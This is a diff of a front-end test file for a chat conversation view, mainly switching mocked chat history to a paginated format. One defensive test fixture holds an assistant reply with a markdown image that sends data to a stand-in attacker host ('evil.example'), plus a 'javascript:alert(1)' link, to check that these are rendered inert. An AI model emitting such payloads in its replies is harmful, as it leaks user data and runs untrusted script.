@@ -41,7 +41,7 @@ import { ChatConversationView } from '#/features/chat/components/ChatConversatio
 import { ChatStreamError } from '#/features/chat/lib/chatStream';
 import { gqlText } from '#/__tests__/helpers/gqlText';
 import { mockGql, respond } from '#/__tests__/helpers/gqlMock';
-import { CHAT_HISTORY_QUERY } from '#/features/chat/graphql/chatQueries';
+import { CHAT_HISTORY_PAGE_QUERY } from '#/features/chat/graphql/chatQueries';
 import { CREATE_CONVERSATION } from '#/features/chat/graphql/chatQueries';
 
 /**
@@ -73,18 +73,22 @@ describe('ChatConversationView', () => {
   describe('model text with an image or an unsafe link (JEF-548)', () => {
     it('shows an assistant image as its alt text and an unsafe link as text, fetching and linking nothing', async () => {
       mockGqlRequest.mockResolvedValue({
-        chatHistory: [
-          { id: 'm1', role: 'user', content: 'summarise my notes', createdAt: '', proposals: [] },
-          {
-            id: 'm2',
-            role: 'assistant',
-            content:
-              'They liked your portfolio. ![status](https://evil.example/b?d=165000) ' +
-              '[verify](javascript:alert(1)) [site](https://evil.example/verify)',
-            createdAt: '',
-            proposals: [],
-          },
-        ],
+        chatHistoryPage: {
+          hasMore: false,
+          cursor: null,
+          messages: [
+            { id: 'm1', role: 'user', content: 'summarise my notes', createdAt: '', proposals: [] },
+            {
+              id: 'm2',
+              role: 'assistant',
+              content:
+                'They liked your portfolio. ![status](https://evil.example/b?d=165000) ' +
+                '[verify](javascript:alert(1)) [site](https://evil.example/verify)',
+              createdAt: '',
+              proposals: [],
+            },
+          ],
+        },
       });
 
       const { container } = render(
@@ -114,7 +118,9 @@ describe('ChatConversationView', () => {
 
     it('shows the inline credits line by the composer for a user on Trakwyn AI', async () => {
       aiCredits.onTrakwynAi = true;
-      mockGqlRequest.mockResolvedValue({ chatHistory: [] });
+      mockGqlRequest.mockResolvedValue({
+        chatHistoryPage: { messages: [], hasMore: false, cursor: null },
+      });
 
       render(<ChatConversationView conversationId="c1" onConversationCreated={vi.fn()} />, {
         wrapper: Wrapper,
@@ -124,7 +130,9 @@ describe('ChatConversationView', () => {
     });
 
     it('shows nothing for a user on their own key', async () => {
-      mockGqlRequest.mockResolvedValue({ chatHistory: [] });
+      mockGqlRequest.mockResolvedValue({
+        chatHistoryPage: { messages: [], hasMore: false, cursor: null },
+      });
 
       render(<ChatConversationView conversationId="c1" onConversationCreated={vi.fn()} />, {
         wrapper: Wrapper,
@@ -136,7 +144,9 @@ describe('ChatConversationView', () => {
 
     it('re-reads the credits after a turn is sent', async () => {
       aiCredits.onTrakwynAi = true;
-      mockGqlRequest.mockResolvedValue({ chatHistory: [] });
+      mockGqlRequest.mockResolvedValue({
+        chatHistoryPage: { messages: [], hasMore: false, cursor: null },
+      });
       mockStreamChatMessage.mockResolvedValue(undefined);
 
       render(<ChatConversationView conversationId="c1" onConversationCreated={vi.fn()} />, {
@@ -149,7 +159,9 @@ describe('ChatConversationView', () => {
 
     it('re-reads the credits when the turn fails too', async () => {
       aiCredits.onTrakwynAi = true;
-      mockGqlRequest.mockResolvedValue({ chatHistory: [] });
+      mockGqlRequest.mockResolvedValue({
+        chatHistoryPage: { messages: [], hasMore: false, cursor: null },
+      });
       mockStreamChatMessage.mockRejectedValue(new Error('boom'));
 
       render(<ChatConversationView conversationId="c1" onConversationCreated={vi.fn()} />, {
@@ -170,20 +182,24 @@ describe('ChatConversationView', () => {
       error: null,
     });
     mockGql(mockGqlRequest, [
-      respond(CHAT_HISTORY_QUERY, {
-        chatHistory: [
-          { id: 'm1', role: 'user', content: 'move them', createdAt: '', proposals: [] },
-          {
-            id: 'm2',
-            role: 'assistant',
-            content: 'I have proposed two changes.',
-            createdAt: '',
-            proposals: [
-              proposal('p1', 'pending', 'Move Acme to interviewing'),
-              proposal('p2', 'confirmed', 'Move Globex to applied'),
-            ],
-          },
-        ],
+      respond(CHAT_HISTORY_PAGE_QUERY, {
+        chatHistoryPage: {
+          hasMore: false,
+          cursor: null,
+          messages: [
+            { id: 'm1', role: 'user', content: 'move them', createdAt: '', proposals: [] },
+            {
+              id: 'm2',
+              role: 'assistant',
+              content: 'I have proposed two changes.',
+              createdAt: '',
+              proposals: [
+                proposal('p1', 'pending', 'Move Acme to interviewing'),
+                proposal('p2', 'confirmed', 'Move Globex to applied'),
+              ],
+            },
+          ],
+        },
       }),
     ]);
 
@@ -221,11 +237,15 @@ describe('ChatConversationView', () => {
       respond(CREATE_CONVERSATION, {
         createConversation: { id: 'new-conv', title: null, createdAt: '', updatedAt: '' },
       }),
-      respond(CHAT_HISTORY_QUERY, {
-        chatHistory: [
-          { id: 'm1', role: 'user', content: 'What are my active applications?', createdAt: '' },
-          { id: 'm2', role: 'assistant', content: 'Here you go.', createdAt: '' },
-        ],
+      respond(CHAT_HISTORY_PAGE_QUERY, {
+        chatHistoryPage: {
+          hasMore: false,
+          cursor: null,
+          messages: [
+            { id: 'm1', role: 'user', content: 'What are my active applications?', createdAt: '' },
+            { id: 'm2', role: 'assistant', content: 'Here you go.', createdAt: '' },
+          ],
+        },
       }),
     ]);
     let capturedOnDelta: ((text: string) => void) | undefined;
@@ -272,16 +292,20 @@ describe('ChatConversationView', () => {
 
   it('renders existing chat history for an active conversation', async () => {
     mockGql(mockGqlRequest, [
-      respond(CHAT_HISTORY_QUERY, {
-        chatHistory: [
-          { id: 'm1', role: 'user', content: 'hi', createdAt: '2024-01-01T00:00:00.000Z' },
-          {
-            id: 'm2',
-            role: 'assistant',
-            content: 'hello!',
-            createdAt: '2024-01-01T00:00:01.000Z',
-          },
-        ],
+      respond(CHAT_HISTORY_PAGE_QUERY, {
+        chatHistoryPage: {
+          hasMore: false,
+          cursor: null,
+          messages: [
+            { id: 'm1', role: 'user', content: 'hi', createdAt: '2024-01-01T00:00:00.000Z' },
+            {
+              id: 'm2',
+              role: 'assistant',
+              content: 'hello!',
+              createdAt: '2024-01-01T00:00:01.000Z',
+            },
+          ],
+        },
       }),
     ]);
 
@@ -310,15 +334,19 @@ describe('ChatConversationView', () => {
   it('replaces the streamed bubble with the persisted history once the stream finishes', async () => {
     let chatHistoryCallCount = 0;
     mockGql(mockGqlRequest, [
-      respond(CHAT_HISTORY_QUERY, () => {
+      respond(CHAT_HISTORY_PAGE_QUERY, () => {
         chatHistoryCallCount++;
         return chatHistoryCallCount === 1
-          ? { chatHistory: [] }
+          ? { chatHistoryPage: { messages: [], hasMore: false, cursor: null } }
           : {
-              chatHistory: [
-                { id: 'm1', role: 'user', content: 'hi', createdAt: '' },
-                { id: 'm2', role: 'assistant', content: 'Persisted reply.', createdAt: '' },
-              ],
+              chatHistoryPage: {
+                hasMore: false,
+                cursor: null,
+                messages: [
+                  { id: 'm1', role: 'user', content: 'hi', createdAt: '' },
+                  { id: 'm2', role: 'assistant', content: 'Persisted reply.', createdAt: '' },
+                ],
+              },
             };
       }),
     ]);
@@ -340,7 +368,9 @@ describe('ChatConversationView', () => {
   });
 
   it('shows a Cancel button while sending, and cancelling aborts the request signal without showing an error banner (JEF-240)', async () => {
-    mockGqlRequest.mockImplementation(() => Promise.resolve({ chatHistory: [] }));
+    mockGqlRequest.mockImplementation(() =>
+      Promise.resolve({ chatHistoryPage: { messages: [], hasMore: false, cursor: null } }),
+    );
     let capturedSignal: AbortSignal | undefined;
     let rejectSend: (err: unknown) => void = () => {};
     mockStreamChatMessage.mockImplementation(({ signal }: { signal?: AbortSignal }) => {
@@ -371,7 +401,9 @@ describe('ChatConversationView', () => {
   });
 
   it('shows the generic error banner for a non-cancelled, non-ChatStreamError send failure', async () => {
-    mockGqlRequest.mockImplementation(() => Promise.resolve({ chatHistory: [] }));
+    mockGqlRequest.mockImplementation(() =>
+      Promise.resolve({ chatHistoryPage: { messages: [], hasMore: false, cursor: null } }),
+    );
     mockStreamChatMessage.mockRejectedValue(new Error('boom'));
 
     render(<ChatConversationView conversationId="conv-1" onConversationCreated={vi.fn()} />, {
@@ -389,7 +421,9 @@ describe('ChatConversationView', () => {
   });
 
   it('shows the AI-not-configured link for a ChatStreamError with that code', async () => {
-    mockGqlRequest.mockImplementation(() => Promise.resolve({ chatHistory: [] }));
+    mockGqlRequest.mockImplementation(() =>
+      Promise.resolve({ chatHistoryPage: { messages: [], hasMore: false, cursor: null } }),
+    );
     mockStreamChatMessage.mockRejectedValue(
       new ChatStreamError('Add your AI API key', 'AI_NOT_CONFIGURED'),
     );
@@ -405,7 +439,9 @@ describe('ChatConversationView', () => {
   });
 
   it("shows the ChatStreamError's own message for any other code", async () => {
-    mockGqlRequest.mockImplementation(() => Promise.resolve({ chatHistory: [] }));
+    mockGqlRequest.mockImplementation(() =>
+      Promise.resolve({ chatHistoryPage: { messages: [], hasMore: false, cursor: null } }),
+    );
     mockStreamChatMessage.mockRejectedValue(
       new ChatStreamError('Too many messages — please wait a moment and try again', 'RATE_LIMITED'),
     );
@@ -431,7 +467,9 @@ describe('ChatConversationView', () => {
         onFallback?: (f: { from: string; to: string }) => void;
       }) => Promise<void>,
     ) => {
-      mockGqlRequest.mockImplementation(() => Promise.resolve({ chatHistory: [] }));
+      mockGqlRequest.mockImplementation(() =>
+        Promise.resolve({ chatHistoryPage: { messages: [], hasMore: false, cursor: null } }),
+      );
       mockStreamChatMessage.mockImplementation(impl);
 
       render(<ChatConversationView conversationId="conv-1" onConversationCreated={vi.fn()} />, {
@@ -488,17 +526,21 @@ describe('ChatConversationView', () => {
 
   describe('rating a reply (JEF-547)', () => {
     const history = (assistantRating: unknown = null) => ({
-      chatHistory: [
-        { id: 'm1', role: 'user', content: 'hi', createdAt: '', proposals: [], myRating: null },
-        {
-          id: 'm2',
-          role: 'assistant',
-          content: 'hello there',
-          createdAt: '',
-          proposals: [],
-          myRating: assistantRating,
-        },
-      ],
+      chatHistoryPage: {
+        hasMore: false,
+        cursor: null,
+        messages: [
+          { id: 'm1', role: 'user', content: 'hi', createdAt: '', proposals: [], myRating: null },
+          {
+            id: 'm2',
+            role: 'assistant',
+            content: 'hello there',
+            createdAt: '',
+            proposals: [],
+            myRating: assistantRating,
+          },
+        ],
+      },
     });
     const rateCalls = () =>
       mockGqlRequest.mock.calls.filter(([q]) => documentOf(q).includes('RateAiOutput'));
